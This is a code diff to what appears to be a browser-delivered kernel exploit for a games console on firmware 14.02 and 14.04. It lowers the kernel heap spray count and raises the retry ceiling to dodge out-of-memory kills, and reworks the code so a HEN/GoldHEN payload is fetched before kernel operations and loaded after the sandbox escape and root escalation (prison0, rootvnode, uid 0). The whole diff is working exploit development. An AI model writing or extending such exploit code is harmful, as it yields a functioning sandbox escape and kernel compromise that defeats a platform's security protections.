@@ -73,9 +73,10 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  // run19: sprays 192→96 to halve kernel spray (~137MB→~68MB).
-  // 137MB pinned = OOM on any post-primitive allocation. Host reads window.TUNE.
-  sprays: 96,
+  // run20: sprays 96→48, ceiling 63→80.
+  // core.js ~42MB hardcoded + 48 sprays ~24MB = ~66MB total (under OOM threshold).
+  // ceiling raised to 80: more retries compensate for lower spray hit rate.
+  sprays: 48,
   object: 128,
   window: 0x4000,
   entries: 420,
@@ -84,7 +85,7 @@ const TUNE = {
   spare: 8,
   units: 15,
   batch: 60,
-  ceiling: 63,
+  ceiling: 80,
 };
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
@@ -1123,10 +1124,11 @@ async function attempt(ctx, opts) {
     say("[preflight] Unsupported user agent; refusing to run exploit");
     return false;
   }
-  // fw-aware preflight: skip HEN fetch on 14.04 (run18).
-  // Root cause: await fetchBytes while 137 MB spray is pinned trips kernel OOM.
-  // Kernel escape (prison0/rootvnode/uid-0) does not need HEN loaded.
-  // HEN installation is deferred to a future run once the escape is confirmed.
+  // run20: pre-fetch HEN before kernel ops on both paths.
+  // 14.04: hen1404.bin (293532b) fetched before pinCore/seedStubs -- at this point
+  //   only ~66MB is pinned (sprays=48), well under the OOM threshold.
+  // 14.02: hen1402_184.bin as before. vorab passed to loadPayload -- no second fetch
+  //   needed after escape, eliminating the post-uid-0 network round-trip.
   let preflightHen = null;
   if (!is1404) {
     const henBin14 = "hen1402_184.bin";
@@ -1145,7 +1147,17 @@ async function attempt(ctx, opts) {
     }
     say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin14 + ")");
   } else {
-    say("[18-noh] 14.04: HEN fetch skipped (run18 escape-only mode -- avoids OOM during await)");
+    say("[20-pre] 14.04: pre-fetching hen1404.bin before kernel ops");
+    preflightHen = await fetchBytes("hen1404.bin", "prefetch");
+    if (!preflightHen || !preflightHen.length) {
+      say("[20-pre] hen1404.bin missing or empty -- kernel escape only");
+      preflightHen = null;
+    } else if (preflightHen[0] !== 0xe9) {
+      say("[20-pre] hen1404.bin bad magic 0x" + preflightHen[0].toString(16) + " -- kernel escape only");
+      preflightHen = null;
+    } else {
+      say("[20-pre] hen1404.bin OK " + preflightHen.length + "b -- kernel ops starting");
+    }
   }
   say("[17a] hen-block-done -- probe section starting");
 
@@ -2407,18 +2419,14 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   // RCMgr kernel-code mutations. This feature is not required to initialize HEN.
 
   /* ---- EXERCISE ps4-hen RAW PAYLOAD, NO BINARY REWRITES ----
-     14.04 path (run18): HEN install skipped -- escape-only mode.
-       Root cause: loadPayload fires another await fetchBytes while 137 MB spray
-       is pinned, tripping the kernel OOM killer.  The kernel escape (uid=0,
-       prison0, rootvnode) is complete before this block; HEN is not needed to
-       prove it.  HEN installation will be addressed once the escape is confirmed
-       working on 14.04 hardware.
-     14.02 path: hen1402_184.bin (Scene-Collective pre-release-main-184). */
+     run20: both paths use vorab (pre-fetched blob) -- no second network fetch after escape.
+     14.04: hen1404.bin (293532b, GoldHEN 2.4b18.9) pre-fetched before kernel ops.
+     14.02: hen1402_184.bin pre-fetched in preflight block above. */
   if (!is1404) {
     const payloadFile = "hen1402_184.bin";
     say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw 14.02");
     try {
-      iface.payload = await loadPayload(payloadFile);
+      iface.payload = await loadPayload(payloadFile, preflightHen);
     } catch (e) {
       say("[p] Error starting HEN thread: " + (e && e.message));
       iface.payload = false;
@@ -2441,8 +2449,30 @@ say("[17c] surf-probes-done -- entering apm-preflight");
       }, 4000);
     })();
   } else {
-    say("[18-noh-p] 14.04: HEN load skipped (run18 escape-only) -- kernel escape confirmed if [9] appeared above");
-    iface.payload = null;
+    if (preflightHen) {
+      say("[p] 14.04: loading hen1404.bin (pre-fetched " + preflightHen.length + "b)");
+      try {
+        iface.payload = await loadPayload("hen1404.bin", preflightHen);
+      } catch (e) {
+        say("[p] 14.04 HEN error: " + (e && e.message));
+        iface.payload = false;
+      }
+      if (!iface.payload) {
+        say("[p] 14.04 HEN thread did NOT start");
+      } else {
+        say("[p] 14.04 HEN thread started -- GoldHEN should be active");
+        (function() {
+          var _k = k, _kbase = kbase, _is1404 = is1404;
+          setTimeout(function() {
+            try { verifyHenHooks(_k, _kbase, _is1404); }
+            catch (e) { say("[hen-beacon] threw: " + (e && e.message)); }
+          }, 4000);
+        })();
+      }
+    } else {
+      say("[20-noh-p] 14.04: hen1404.bin not available -- kernel escape confirmed if [9] appeared above");
+      iface.payload = null;
+    }
   }
 
   return iface;
